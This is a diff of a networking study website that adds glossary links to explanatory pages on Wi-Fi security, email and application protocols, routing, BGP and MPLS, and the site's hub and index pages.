+All enterprise and home Wi-Fi deployments. The AP manages the BSS, handles [authentication](/glossary/), and
 Bridges traffic between wireless clients and the wired network.
 
 **Ad-hoc mode (IBSS -- Independent BSS):** Clients communicate directly with each other without an
@@ -15911,7 +15911,7 @@ Control frames assist in the delivery of data frames. They do not carry upper-la
 
 </div>
 
-RTS/CTS is used to mitigate the hidden node problem. Before transmitting a data frame, the sender
+RTS/CTS is used to mitigate the hidden [node](/glossary/) problem. Before transmitting a data frame, the sender
 Broadcasts an RTS. The receiver responds with a CTS. All stations hearing the CTS defer transmission
 for the duration specified in the CTS, even if they did not hear the RTS.
 
@@ -15943,7 +15943,7 @@ Access categories: Voice, Video, Best Effort, and Background.
 WEP was the original 802.11 security standard. It is catastrophically broken and must never be used.
 
 - **Key length:** 40-bit or 104-bit (the "64-bit" and "128-bit" labels include the 24-bit IV)
-- **Encryption:** RC4 stream cipher
+- **[Encryption](/glossary/):** RC4 stream cipher
 - **Integrity:** CRC-32 (not a cryptographic MAC)
 
 Flaws:
@@ -15961,7 +15961,7 @@ Minute.
 
 WPA was an interim solution designed to address WEP's weaknesses before 802.11i was finalized.
 
-- **Encryption:** TKIP (Temporal Key Integrity Protocol) -- still uses RC4, but adds a per-packet
+- **Encryption:** TKIP (Temporal Key Integrity Protocol) -- still uses RC4, but adds a per-[packet](/glossary/)
   key mixing function, a 48-bit IV, and a cryptographic MIC (Michael).
 - **Authentication:** WPA-Personal (PSK) or WPA-Enterprise (802.1X/RADIUS)
 - **Key derivation:** PBKDF2 with 4096 iterations, HMAC-SHA1
@@ -15982,7 +15982,7 @@ WPA2 is the current minimum standard for Wi-Fi security.
   $$
   \mathrm{PMK} = \mathrm{PBKDF2}-HMAC-SHA1(\mathrm{passphrase, \mathrm{SSID, 4096, 256\mathrm{ bits)}}}
   $$
-- **WPA2-Enterprise (802.1X):** Uses a RADIUS server for per-user authentication. Supports EAP
+- **WPA2-Enterprise (802.1X):** Uses a RADIUS [server](/glossary/) for per-user authentication. Supports EAP
   methods like EAP-TLS (certificate-based), PEAP-MSCHAPv2, and EAP-TTLS.
 
 **4-way handshake:** WPA2 uses a 4-message handshake between the AP (authenticator) and the client
@@ -16001,7 +16001,7 @@ WPA3 addresses several weaknesses in WPA2:
 
 | Feature                   | WPA2                           | WPA3                                    |
 | ------------------------- | ------------------------------ | --------------------------------------- |
-| Offline dictionary attack | Possible on captured handshake | Prevented by SAE                        |
+| Offline [dictionary attack](/glossary/) | Possible on captured handshake | Prevented by SAE                        |
 | Forward secrecy           | No                             | Yes (PFS in WPA3-Enterprise)            |
 | Open network encryption   | None                           | OWE (Opportunistic Wireless Encryption) |
 | Key length                | 128-bit default                | 192-bit in WPA3-Enterprise              |
@@ -16616,7 +16616,7 @@ URL: https://networking.wyattau.com/10-email-and-app-protocols/email-and-applica
 ## Email and Application Protocols
 
 Electronic mail and application-layer protocols form the backbone of human communication over the
-Internet. This document examines the architecture, protocols, and security mechanisms that enable
+[Internet](/glossary/). This document examines the architecture, protocols, and security mechanisms that enable
 Reliable message delivery, file transfer, directory services, and time synchronization across
 Distributed systems.
 
@@ -16639,9 +16639,9 @@ message rendering, attachment handling, and the application of local filtering r
 **MTA, Mail Transfer Agent**
 
 The MTA is responsible for routing and relaying messages between mail systems. MTAs implement the
-SMTP protocol (RFC 5321) and communicate with each other on port 25. Well-known MTAs include
+SMTP [protocol](/glossary/) (RFC 5321) and communicate with each other on port 25. Well-known MTAs include
 Postfix, Exim, Sendmail, and Microsoft Exchange. An MTA performs DNS MX record lookups to determine
-the destination mail server for a given domain, manages message queues for retry on transient
+the destination mail [server](/glossary/) for a given domain, manages message queues for retry on transient
 Failures, and applies routing policies. The MTA-to-MTA path may involve multiple relay hops before
 the message reaches its final destination MTA.
 
@@ -16758,7 +16758,7 @@ The complete lifecycle of an email message involves five stages:
    MUA assigns a `Message-ID`Sets the `Date` header, and performs MIME encoding as needed.
 
 2. **Submit**: The MUA connects to the submission MTA ( on port 587) and sends the message using
-   SMTP with authentication (RFC 4954) and TLS (STARTTLS, RFC 3207). The submission MTA validates
+   SMTP with [authentication](/glossary/) (RFC 4954) and TLS (STARTTLS, RFC 3207). The submission MTA validates
    the sender's credentials and accepts or rejects the message.
 
 3. **Relay**: The submission MTA resolves the destination domain's MX records via DNS, establishes
@@ -16884,7 +16884,7 @@ SMTP extensions are advertised in the `EHLO` response and are defined in various
 
 The `STARTTLS` command upgrades the plaintext TCP connection to TLS. The client sends `STARTTLS` The
 server responds with `220`And a standard TLS handshake follows. All subsequent commands are
-Transmitted over the encrypted channel. STARTTLS provides opportunistic encryption on port 25 and
+Transmitted over the encrypted channel. STARTTLS provides opportunistic [encryption](/glossary/) on port 25 and
 should be mandatory on port 587 (submission). After the TLS handshake, the client must re-issue
 `EHLO` to discover extensions available under encryption.
 
@@ -16906,7 +16906,7 @@ Message after receiving the entire body due to size limits.
 **PIPELINING (RFC 2920)**
 
 `PIPELINING` allows the client to send multiple commands without waiting for each response. This
-Reduces round-trip latency, especially over high-latency links. A pipelining client might send
+Reduces round-trip [latency](/glossary/), especially over high-latency links. A pipelining client might send
 `MAIL FROM`, `RCPT TO` (for all recipients), and `DATA` in rapid succession, then read all Responses.
 The client must be prepared to handle errors from any command and roll back accordingly. For
 example, if the first `RCPT TO` is rejected but the second is accepted, the client should not Send
@@ -17028,7 +17028,7 @@ each device sees the same server-side state.
 | Folder operations    | Create, rename, delete, subscribe | Not supported                  |
 | Concurrent access    | Yes, multiple clients             | No, locks mailbox on access    |
 | Offline mode         | Limited, designed for online use  | Full, designed for offline use |
-| Bandwidth efficiency | High (fetch what is needed)       | Low (downloads everything)     |
+| [Bandwidth](/glossary/) efficiency | High (fetch what is needed)       | Low (downloads everything)     |
 | Quota support        | Yes (RFC 2087)                    | No                             |
 | Push notifications   | Yes (IDLE, RFC 2177)              | No                             |
 
@@ -17218,7 +17218,7 @@ S: A006 OK IDLE terminated
 
 POP3 is defined in RFC 1939 and operates on port 110 for plaintext and port 995 for implicit TLS
 (POP3S). POP3 is a simple protocol designed for downloading messages from a server to a local
-Client. It has three phases: authorization, transaction, and update.
+Client. It has three phases: [authorization](/glossary/), transaction, and update.
 
 POP3 is stateless between sessions. It does not support server-side folder management, partial
 Message retrieval beyond `TOP`Or concurrent access by multiple clients. Its simplicity makes it
@@ -17346,12 +17346,12 @@ FTP operates in two data transfer modes:
 
 _Active mode_: The client opens a random port and communicates it to the server via the `PORT`
 Command. The server initiates the data connection from port 20 to the client's specified port. This
-Mode fails when the client is behind a NAT or firewall because the server-initiated Connection is
+Mode fails when the client is behind a NAT or [firewall](/glossary/) because the server-initiated Connection is
 blocked.
 
 _Passive mode_: The client sends the `PASV` command. The server opens a random port and returns its
 IP and port number. The client initiates the data connection to the server. Extended Passive Mode
-(`EPSV`RFC 2428) supports IPv6 by returning only a port number without an IP. Passive mode is the
+(`EPSV`RFC 2428) supports [IPv6](/glossary/) by returning only a port number without an IP. Passive mode is the
 Default in modern clients because it works through NAT and firewalls.
 
 **FTPS (FTP over TLS/SSL)**, RFC 4217
@@ -17423,7 +17423,7 @@ Algorithm.
 NTP organizes time sources into a stratum hierarchy. Stratum 1 servers are directly synchronized to
 A reference clock (GPS receiver, atomic clock, or radio clock such as WWVB). Stratum 2 servers
 Synchronize to stratum 1 servers, stratum 3 to stratum 2, and so on. The maximum recommended stratum
-is 15; stratum 16 indicates an unsynchronized clock (the `INSYNC` bits are clear in the NTP packet's
+is 15; stratum 16 indicates an unsynchronized clock (the `INSYNC` bits are clear in the NTP [packet](/glossary/)'s
 `LI` field). Each server reports its stratum level, allowing clients to select the best available
 Source.
 
@@ -17443,7 +17443,7 @@ monotonic time progression.
 
 Unauthenticated NTP is vulnerable to man-in-the-middle attacks where an attacker can shift the
 Target clock arbitrarily. NTP Authentication (RFC 5905 Appendix C) provides message integrity using
-Symmetric key cryptography (MD5 or SHA1-based MAC, though SHA1 is deprecated). Network Time Security
+Symmetric key [cryptography](/glossary/) (MD5 or SHA1-based MAC, though SHA1 is deprecated). Network Time Security
 (NTS, RFC 8915) adds TLS-based key exchange and authenticated encryption to NTP, providing both
 Integrity and authentication without pre-shared symmetric keys. NTS uses a separate TLS handshake
 (on port 443) to establish key material, then uses AEAD (AES-SIV-CMAC-256 or ChaCha20-Poly1305) to
@@ -17612,7 +17612,7 @@ example.com. IN TXT "v=spf1 ip4:192.0.2.0/24 include:_spf.google.com ~all"
 | `include:domain` | Includes the SPF policy of the specified domain recursively.                  |
 | `a`              | Matches if the sender's IP matches an A record of the domain.                 |
 | `mx`             | Matches if the sender's IP matches an MX record of the domain.                |
-| `ip4:cidr`       | Matches if the sender's IP is within the specified IPv4 CIDR range.           |
+| `ip4:cidr`       | Matches if the sender's IP is within the specified [IPv4](/glossary/) CIDR range.           |
 | `ip6:cidr`       | Matches if the sender's IP is within the specified IPv6 CIDR range.           |
 | `ptr`            | Matches if the reverse DNS of the sender resolves to the domain (deprecated). |
 | `exists:domain`  | Matches if the specified domain resolves to any address.                      |
@@ -17922,7 +17922,7 @@ Email protocols follow a postal system analogy. SMTP is like dropping a letter a
 ## Index
 URL: https://networking.wyattau.com/10-email-and-app-protocols/
 
-This section covers computer networking fundamentals, from protocol layers to network security. These concepts underpin modern distributed systems and internet infrastructure.
+This section covers computer networking fundamentals, from [protocol](/glossary/) layers to network security. These concepts underpin modern distributed systems and [internet](/glossary/) infrastructure.
 
 # Email And App Protocols
 
@@ -17993,7 +17993,7 @@ Wyatt's Notes provides thorough study materials for computer networking. These n
 
 These notes are developed by **Wyatt**, an educator and content creator with expertise in network engineering and distributed systems. Content follows a structured progression from physical layer concepts through application protocols to network security.
 
-Materials emphasise the layered model that organises networking, connecting each layer to practical protocols and real-world applications. Every concept includes protocol analysis and explains the design decisions that shape modern networks.
+Materials emphasise the layered model that organises networking, connecting each layer to practical protocols and real-world applications. Every concept includes [protocol](/glossary/) analysis and explains the design decisions that shape modern networks.
 
 ### What You'll Find
 
@@ -18001,7 +18001,7 @@ Materials emphasise the layered model that organises networking, connecting each
 - **Transport protocols** with TCP reliability and UDP performance
 - **Network layer** covering IP addressing, routing, and subnetting
 - **Application protocols** including HTTP, DNS, and DHCP
-- **Network security** with firewalls, encryption, and authentication
+- **Network security** with firewalls, [encryption](/glossary/), and [authentication](/glossary/)
 
 ### Credentials
 
@@ -18117,7 +18117,7 @@ message to another", you have the background.
 
 ## Intuition
 
-Sending a message across the internet requires solving several unrelated
+Sending a message across the [internet](/glossary/) requires solving several unrelated
 problems at once: finding the destination machine, delivering the bits without
 error, splitting the message into transmittable chunks, and making the chunks
 mean something to the receiving application. Solving all four in one mechanism
@@ -18127,9 +18127,9 @@ own problem requires, and hands it down. The receiving machine unwraps in
 reverse.
 
 The envelopes are real. A web page's response travels inside a TCP segment,
-inside an IP packet, inside an Ethernet frame; three layers of header, each
+inside an IP [packet](/glossary/), inside an [Ethernet](/glossary/) frame; three layers of header, each
 read and removed by a different device on the path. The vocabulary of the whole
-subject; packet, segment, frame, encapsulation; is the vocabulary of those
+subject; packet, segment, frame, [encapsulation](/glossary/); is the vocabulary of those
 envelopes.
 
 ## 1. The four problems, and the four layers
@@ -18138,7 +18138,7 @@ For loading a web page, four problems must be solved, and the layers answer
 them top to bottom:
 
 1. **Application** (HTTP): *what does the message mean?* The browser asks for
-   `/index.html`; the server returns bytes that the browser renders.
+   `/index.html`; the [server](/glossary/) returns bytes that the browser renders.
 2. **Transport** (TCP or UDP): *did it arrive complete and in order?* TCP
    numbers every byte, retransmits losses, and throttles the sender when the
    network is congested. UDP sends once and hopes; used when speed matters
@@ -18146,18 +18146,18 @@ them top to bottom:
 3. **Internet** (IP): *which machine, and how do the bits cross the network to
    it?* IP addresses identify machines; routers forward packets hop by hop
    toward the destination.
-4. **Link** (Ethernet, Wi-Fi): *how do bits cross one physical cable or radio
+4. **Link** (Ethernet, Wi-Fi): *how do bits cross one physical [cable](/glossary/) or radio
    link?* Each hop on the path has its own link layer; a packet may traverse
    Ethernet, then fibre, then Wi-Fi, with the frame rewritten at every hop.
 
-**Definition.** **Encapsulation** is the wrapping of each layer's payload in
+**Definition.** **Encapsulation** is the wrapping of each layer's [payload](/glossary/) in
 the layer below's header. The received frame is unwrapped in reverse: link
 header removed, IP header read and removed, TCP header read and removed, the
 HTTP response delivered to the browser.
 
 **Why the envelopes matter.** Each header is *addressed to a different kind of
 reader*: the link header is read by the next device on the wire and then
-discarded; the IP header is read by every router on the path; the TCP header is
+discarded; the IP header is read by every [router](/glossary/) on the path; the TCP header is
 read only by the destination machine's operating system; the HTTP response is
 read only by the browser. Understanding a networking problem starts by asking
 which layer's header is the problem; and the answer determines which device
@@ -18171,7 +18171,7 @@ in *frames*. The words name the same bytes at different layers, and using the
 layer's word is how you show which layer's problem you are discussing.
 
 **Definition.** A **router** forwards packets between networks, reading the IP
-header and choosing the next hop. A **switch** forwards frames within one
+header and choosing the next hop. A **[switch](/glossary/)** forwards frames within one
 network, reading the link header; it never sees the IP header.
 
 **Definition.** **DNS** (Domain Name System) translates `wyattau.com` into an
@@ -18196,7 +18196,7 @@ at its job; which is how network problems are diagnosed: find the layer.
 
 **TCP** provides a *byte stream*: what the sender writes, in order, arrives at
 the receiver. It retransmits losses, reorders out-of-order arrivals, throttles
-the sender on congestion, and discards duplicates. The cost: latency on loss,
+the sender on congestion, and discards duplicates. The cost: [latency](/glossary/) on loss,
 head-of-line blocking (one lost segment delays every later one), and a
 connection setup handshake.
 
@@ -18216,7 +18216,7 @@ and every replacement serves the same interface to the application above.
 1. At which layer is a **router** reading, and at which layer a **switch**?
    (§2)
 2. Your browser resolves a name, then opens a connection, then sends a request.
-   Name the protocol and the transport used at each of the three steps. (§2)
+   Name the [protocol](/glossary/) and the transport used at each of the three steps. (§2)
 3. Why does a video call use UDP rather than TCP? State the trade in one
    sentence. (§3)
 4. What is the difference between a port and an IP address? (§2)
@@ -18272,13 +18272,13 @@ URL: https://networking.wyattau.com/bgp-and-routing-protocols/
 ## Overview
 
 Routing is the process of selecting a path across a network for traffic to travel from a source to a
-Destination. Every packet your systems send -- whether it is an API call to another data center, a
-DNS query to a resolver, or a user request to your load balancer -- relies on routing protocols to
+Destination. Every [packet](/glossary/) your systems send -- whether it is an API call to another data center, a
+DNS query to a resolver, or a user request to your [load balancer](/glossary/) -- relies on routing protocols to
 Determine where it goes.
 
-This section covers the full spectrum of routing, from static routes on a single router to BGP
-Sessions between autonomous systems that make the Internet function. The emphasis is on practical
-Understanding: what each protocol does, how it makes decisions, where it fails, and how to
+This section covers the full spectrum of routing, from static routes on a single [router](/glossary/) to BGP
+Sessions between autonomous systems that make the [Internet](/glossary/) function. The emphasis is on practical
+Understanding: what each [protocol](/glossary/) does, how it makes decisions, where it fails, and how to
 Troubleshoot it.
 
 ## Routing Fundamentals
@@ -18286,7 +18286,7 @@ Troubleshoot it.
 ### Routed Protocols vs Routing Protocols
 
 **Definition.** A **routed protocol** is a network-layer protocol that defines the packet format and
-Addressing used to deliver data from source to destination. IP (both IPv4 and IPv6) is a routed
+Addressing used to deliver data from source to destination. IP (both [IPv4](/glossary/) and [IPv6](/glossary/)) is a routed
 Protocol. A **routing protocol** is a protocol that routers use to dynamically share routing
 Information and build their routing tables. OSPF, BGP, and EIGRP are routing protocols.
 
@@ -18304,7 +18304,7 @@ Entry contains:
 | ----------- | --------------------------------------------------------------------------------- |
 | Destination | The network or host address being routed to (prefix)                              |
 | Mask        | The subnet mask defining the prefix length                                        |
-| Gateway     | The next-hop IP address                                                           |
+| [Gateway](/glossary/)     | The next-hop IP address                                                           |
 | Interface   | The outgoing interface to reach the next hop                                      |
 | Metric      | The cost of the route (lower is preferred unless administrative distance differs) |
 | Protocol    | How the route was learned (connected, static, OSPF, BGP, etc.)                    |
@@ -18337,7 +18337,7 @@ Routes enter the routing table from three sources:
    Administrative distance: 0. These are always the most trusted.
 
 2. **Static routes.** Manually configured by an administrator. Administrative distance: 1 (default),
-   configurable. Used when the network topology is simple or you need explicit control.
+   configurable. Used when the network [topology](/glossary/) is simple or you need explicit control.
 
 3. **Dynamic routes.** Learned through routing protocols (OSPF, BGP, EIGRP, RIP, IS-IS). Each
    protocol has a default administrative distance.
@@ -18397,7 +18397,7 @@ ip route 192.168.2.0 255.255.255.0 Ethernet0/1
 ```
 
 :::caution
-Ethernet) requires proxy ARP to function correctly, which can cause unexpected behavior. Prefer
+[Ethernet](/glossary/)) requires proxy ARP to function correctly, which can cause unexpected behavior. Prefer
 Next-hop addresses on multi-access links.
 :::
 
@@ -18444,7 +18444,7 @@ If the primary link to 10.0.0.1 goes down, the floating static route via 10.0.0.
 | Topology changes    | Rare or none                        | Frequent                                 |
 | Administrative load | Low (initially), high to maintain   | Higher initial setup, lower ongoing      |
 | Convergence         | None (or manual failover)           | Automatic                                |
-| Bandwidth usage     | None                                | Protocol overhead                        |
+| [Bandwidth](/glossary/) usage     | None                                | Protocol overhead                        |
 | Predictability      | Full control                        | Protocol-dependent                       |
 | Scalability         | Poor                                | Good                                     |
 | Typical use case    | Stub networks, default routes, DMZs | Enterprise backbones, ISP core, Internet |
@@ -18503,8 +18503,8 @@ Networks. For anything beyond a lab or a tiny office, use OSPF instead.
 | -------------- | ------------------------ | ------------------------- |
 | Transport      | UDP port 520             | UDP port 520              |
 | Subnet masks   | Not supported (classful) | Included (classless/VLSM) |
-| Authentication | None                     | Plain text or MD5         |
-| Updates        | Broadcast                | Multicast (224.0.0.9)     |
+| [Authentication](/glossary/) | None                     | Plain text or MD5         |
+| Updates        | [Broadcast](/glossary/)                | Multicast (224.0.0.9)     |
 | Next-hop       | Not supported            | Supported                 |
 
 </div>
@@ -18525,7 +18525,7 @@ RIP implements several mechanisms to prevent routing loops:
 **Maximum hop count (16 = unreachable):** A route that increments past 15 hops is discarded.
 
 **Split horizon:** A router does not advertise a route back out the interface through which it was
-Learned. This prevents the classic two-node routing loop.
+Learned. This prevents the classic two-[node](/glossary/) routing loop.
 
 **Route poisoning:** When a route becomes unreachable, the router advertises it with a metric of 16
 (infinity) instead of waiting for the hold-down timer to expire. This speeds convergence.
@@ -18715,7 +18715,7 @@ is the IGP of choice for many Tier-1 ISPs.
 ### NET Addresses
 
 IS-IS routers are identified by **Network Entity Titles** (NETs), which are NSAP addresses with an
-N-SEL (Network Service Access Point Selector) of 00. A NET has the format:
+N-SEL (Network Service [Access Point](/glossary/) Selector) of 00. A NET has the format:
 
 ```
 AreaID.SystemID.NSEL
@@ -18920,7 +18920,7 @@ interface Loopback0
 ### NLRI
 
 **Definition.** **Network Layer Reachability Information** (NLRI) is the set of IP prefixes that a
-BGP speaker advertises. In IPv4 unicast BGP, NLRI is a prefix and length (e.g., 203.0.113.0/24). In
+BGP speaker advertises. In IPv4 [unicast](/glossary/) BGP, NLRI is a prefix and length (e.g., 203.0.113.0/24). In
 MP-BGP, NLRI can carry IPv6 prefixes, VPNv4/VPNv6 prefixes, MPLS labels, and more.
 
 ### BGP Path Attributes
@@ -19279,7 +19279,7 @@ inserted between the layer 2 header and the layer 3 header.
 
 ### Label Switching and LSP
 
-1. An **ingress Label Switch Router** (LSR) receives an IP packet, classifies it, and pushes a label
+1. An **ingress Label [Switch](/glossary/) Router** (LSR) receives an IP packet, classifies it, and pushes a label
    onto the packet.
 2. Intermediate LSRs swap the incoming label for an outgoing label based on their label forwarding
    table (LFIB). No IP lookup is performed.
@@ -19584,7 +19584,7 @@ Flapping rather than suppress the route. Use dampening carefully.
 
 ### Split Horizon Violation Over NBMA
 
-Split horizon is automatically disabled on physical interfaces using Frame Relay encapsulation. On
+Split horizon is automatically disabled on physical interfaces using Frame Relay [encapsulation](/glossary/). On
 NBMA networks (Frame Relay, X.25, ATM), subinterfaces behave differently:
 
 - **Point-to-point subinterfaces:** Split horizon is disabled (correct behavior, since there is only
@@ -19873,7 +19873,7 @@ URL: https://networking.wyattau.com/hub/
 :::note[New to networking? Start here]
 Read **[Before You Begin: How the Layers Fit](/before-you-begin/)** first. It
 builds the layered model from the journey of one web page -- what each layer
-promises, what encapsulation is, and why TCP and UDP are two points on a
+promises, what [encapsulation](/glossary/) is, and why TCP and UDP are two points on a
 guarantee spectrum -- and ends with a self-test.
 :::
 
@@ -19897,9 +19897,9 @@ guarantee spectrum -- and ends with a self-test.
 
 ## Why This Guide Exists
 
-Computer networking is the backbone of modern computing. Every application that communicates over the internet, web browsers, mobile apps, APIs, databases, streaming services, relies on networking protocols and infrastructure. Understanding how networks work is essential for building reliable, secure, and performant systems.
+Computer networking is the backbone of modern computing. Every application that communicates over the [internet](/glossary/), web browsers, mobile apps, APIs, databases, streaming services, relies on networking protocols and infrastructure. Understanding how networks work is essential for building reliable, secure, and performant systems.
 
-This hub page maps every resource on this site. The learning path takes you from the foundational OSI model through IP addressing, transport protocols, application protocols, security, and network tools. Each section includes practical examples, packet captures, and troubleshooting techniques.
+This hub page maps every resource on this site. The learning path takes you from the foundational OSI model through IP addressing, transport protocols, application protocols, security, and network tools. Each section includes practical examples, [packet](/glossary/) captures, and troubleshooting techniques.
 
 ## Table of Contents
 
@@ -19952,18 +19952,18 @@ The OSI (Open Systems Interconnection) model and the TCP/IP model are the concep
 ### Topic Notes
 
 - [OSI and TCP/IP Overview](/01-osi-model/), the seven-layer OSI model and the four-layer TCP/IP model
-- [OSI and TCP/IP](/01-osi-model/osi-and-tcp-ip/), layer functions, protocol mapping, and encapsulation
+- [OSI and TCP/IP](/01-osi-model/osi-and-tcp-ip/), layer functions, [protocol](/glossary/) mapping, and encapsulation
 
 ### Key Concepts
 
 The **OSI model** divides networking into seven layers, each with specific responsibilities:
 
 1. **Physical**, raw bit transmission over physical media (cables, radio waves)
-2. **Data Link**, node-to-node delivery, MAC addresses, and Ethernet frames
+2. **Data Link**, [node](/glossary/)-to-node delivery, MAC addresses, and [Ethernet](/glossary/) frames
 3. **Network**, end-to-end routing, IP addresses, and packet forwarding
 4. **Transport**, reliable (TCP) or unreliable (UDP) data delivery between processes
 5. **Session**, session management and dialog control
-6. **Presentation**, data formatting, encryption, and compression
+6. **Presentation**, data formatting, [encryption](/glossary/), and compression
 7. **Application**, network services to user applications (HTTP, DNS, SMTP)
 
 The **TCP/IP model** simplifies this into four layers: Link, Internet, Transport, and Application. In practice, TCP/IP is the model used on the internet.
@@ -19974,7 +19974,7 @@ The **TCP/IP model** simplifies this into four layers: Link, Internet, Transport
 
 ## IP Addressing
 
-IP addressing is the mechanism that allows packets to be routed from source to destination across interconnected networks. IPv4 and IPv6 are the two versions of the Internet Protocol.
+IP addressing is the mechanism that allows packets to be routed from source to destination across interconnected networks. [IPv4](/glossary/) and [IPv6](/glossary/) are the two versions of the Internet Protocol.
 
 ### Topic Notes
 
@@ -19984,11 +19984,11 @@ IP addressing is the mechanism that allows packets to be routed from source to d
 
 ### Key Concepts
 
-**IPv4 addresses** are 32-bit numbers written in dotted-decimal notation (e.g., 192.168.1.1). There are roughly 4.3 billion IPv4 addresses, not enough for every device on the internet, which is why NAT (Network Address Translation) and IPv6 exist.
+**IPv4 addresses** are 32-bit numbers written in dotted-decimal notation (e.g., 192.168.1.1). There are roughly 4.3 billion IPv4 addresses, not enough for every device on the internet, which is why [NAT (Network Address Translation)](/glossary/) and IPv6 exist.
 
 **Subnetting** divides a network into smaller sub-networks. A subnet mask determines which portion of an IP address identifies the network and which identifies the host. CIDR notation (e.g., /24) specifies the prefix length, the number of network bits.
 
-**IPv6 addresses** are 128-bit numbers written in hexadecimal with colons (e.g., 2001:0db8:85a3::8a2e:0370:7334). IPv6 eliminates the need for NAT and provides a virtually unlimited address space.
+**IPv6 addresses** are 128-bit numbers written in [hexadecimal](/glossary/) with colons (e.g., 2001:0db8:85a3::8a2e:0370:7334). IPv6 eliminates the need for NAT and provides a virtually unlimited address space.
 
 **Private IP ranges** (10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16) are used within local networks and are not routable on the public internet. NAT translates between private and public addresses.
 
@@ -19996,7 +19996,7 @@ IP addressing is the mechanism that allows packets to be routed from source to d
 
 ## TCP and UDP
 
-TCP (Transmission Control Protocol) and UDP (User Datagram Protocol) are the two primary transport layer protocols. They serve different purposes and make different trade-offs between reliability and performance.
+[TCP (Transmission Control Protocol)](/glossary/) and [UDP (User Datagram Protocol)](/glossary/) are the two primary transport layer protocols. They serve different purposes and make different trade-offs between reliability and performance.
 
 ### Topic Notes
 
@@ -20019,7 +20019,7 @@ TCP (Transmission Control Protocol) and UDP (User Datagram Protocol) are the two
 
 ## DNS
 
-DNS (Domain Name System) translates human-readable domain names into IP addresses. It is one of the most critical infrastructure services on the internet, without it, every web request would require users to remember IP addresses.
+[DNS (Domain Name System)](/glossary/) translates human-readable domain names into IP addresses. It is one of the most critical infrastructure services on the internet, without it, every web request would require users to remember IP addresses.
 
 ### Topic Notes
 
@@ -20039,13 +20039,13 @@ DNS (Domain Name System) translates human-readable domain names into IP addresse
 - **MX** specifies mail servers for a domain
 - **TXT** stores arbitrary text (used for verification and SPF records)
 
-**DNS caching** occurs at every level, browser, operating system, recursive resolver, and authoritative server. The TTL (Time to Live) determines how long a record can be cached. Lower TTLs mean faster propagation of changes but more DNS queries.
+**DNS caching** occurs at every level, browser, operating system, recursive resolver, and authoritative [server](/glossary/). The TTL (Time to Live) determines how long a record can be cached. Lower TTLs mean faster propagation of changes but more DNS queries.
 
 ---
 
 ## HTTP and HTTPS
 
-HTTP (HyperText Transfer Protocol) is the foundation of the World Wide Web. HTTPS adds TLS encryption to HTTP, providing confidentiality and integrity for web communication.
+[HTTP (HyperText Transfer Protocol)](/glossary/) is the foundation of the World Wide Web. HTTPS adds TLS encryption to HTTP, providing confidentiality and integrity for web communication.
 
 ### Topic Notes
 
@@ -20066,7 +20066,7 @@ HTTP (HyperText Transfer Protocol) is the foundation of the World Wide Web. HTTP
 
 ## TLS
 
-TLS (Transport Layer Security) provides encryption, authentication, and integrity for network communication. HTTPS is HTTP over TLS, every secure website uses TLS.
+TLS (Transport Layer Security) provides encryption, [authentication](/glossary/), and integrity for network communication. HTTPS is HTTP over TLS, every secure website uses TLS.
 
 ### Topic Notes
 
@@ -20091,14 +20091,14 @@ Network tools are essential for diagnosing, debugging, and understanding network
 ### Topic Notes
 
 - [Network Tools Overview](/07-network-tools/), diagnostic tools and their usage
-- [Network Tools](/07-network-tools/network-tools/), ping, traceroute, netstat, ss, and tcpdump
-- [Traffic Analysis](/07-network-tools/traffic-analysis/), packet captures, Wireshark, and protocol analysis
+- [Network Tools](/07-network-tools/network-tools/), [ping](/glossary/), [traceroute](/glossary/), netstat, ss, and tcpdump
+- [Traffic Analysis](/07-network-tools/traffic-analysis/), packet captures, [Wireshark](/glossary/), and protocol analysis
 
 ### Key Concepts
 
-**ping** tests connectivity by sending ICMP echo requests and measuring round-trip time. It tells you whether a host is reachable and how latency compares to baseline.
+**ping** tests connectivity by sending ICMP echo requests and measuring round-trip time. It tells you whether a host is reachable and how [latency](/glossary/) compares to baseline.
 
-**traceroute** (or tracert on Windows) shows the path packets take to a destination. It identifies which router is causing delays or packet loss.
+**traceroute** (or tracert on Windows) shows the path packets take to a destination. It identifies which [router](/glossary/) is causing delays or [packet loss](/glossary/).
 
 **tcpdump** captures raw packet data on a network interface. It is the most powerful tool for understanding exactly what is happening on the wire. Learn its filter syntax, it is indispensable for debugging.
 
@@ -20117,7 +20117,7 @@ Layer 2 handles communication within a single network segment. Ethernet is the d
 
 **MAC addresses** are 48-bit hardware addresses burned into network interfaces. They are used for local delivery within a network segment, once a packet reaches the destination network, ARP resolves the IP address to a MAC address.
 
-**VLANs** (Virtual LANs) logically segment a physical network. Devices on different VLANs cannot communicate directly, they must go through a router. VLANs improve security and reduce broadcast traffic.
+**VLANs** (Virtual LANs) logically segment a physical network. Devices on different VLANs cannot communicate directly, they must go through a router. VLANs improve security and reduce [broadcast](/glossary/) traffic.
 
 ---
 
@@ -20189,7 +20189,7 @@ Networking knowledge builds in layers, literally. Follow this progression.
 
 Wyatt's Notes is a network of interconnected study sites. The networking content connects to related material:
 
-- **[Security Guide](https://security.wyattau.com/hub)**, network security, cryptography, and penetration testing
+- **[Security Guide](https://security.wyattau.com/hub)**, network security, [cryptography](/glossary/), and penetration testing
 - **[C++ Programming Guide](https://cpp.wyattau.com/hub)**, if you are building networked applications in C++
 - **[Python Programming Guide](https://python.wyattau.com/hub)**, if you are using Python for networking (socket, asyncio)
 - **[Database Design Guide](https://databases.wyattau.com/hub)**, how databases communicate over networks
@@ -20243,18 +20243,18 @@ URL: https://networking.wyattau.com/
 
 ## What This Site Covers
 
-Computer networking from fundamentals to administration: OSI and TCP/IP models, routing and switching, DNS, DHCP, HTTP/HTTPS, firewall configuration, VPNs, network security, and troubleshooting. Practical examples use real equipment and command-line tools.
+Computer networking from fundamentals to administration: OSI and TCP/IP models, routing and switching, DNS, DHCP, HTTP/HTTPS, [firewall](/glossary/) configuration, VPNs, network security, and troubleshooting. Practical examples use real equipment and command-line tools.
 
 ## Why This Matters
 
-Every internet-connected application relies on networking infrastructure that most developers never think about. Understanding how packets traverse networks, how DNS resolves domain names, and how TLS encrypts traffic makes you a more effective engineer. Network knowledge also helps you debug issues that appear to be application bugs but are actually connectivity, latency, or configuration problems.
+Every [internet](/glossary/)-connected application relies on networking infrastructure that most developers never think about. Understanding how packets traverse networks, how DNS resolves domain names, and how TLS encrypts traffic makes you a more effective engineer. Network knowledge also helps you debug issues that appear to be application bugs but are actually connectivity, [latency](/glossary/), or configuration problems.
 
 ## Key Topics
 
 - **Protocols**, TCP, UDP, HTTP, DNS, DHCP, ARP
 - **Infrastructure**, Routers, switches, VLANs, firewalls
 - **Security**, TLS/SSL, IPsec, network segmentation
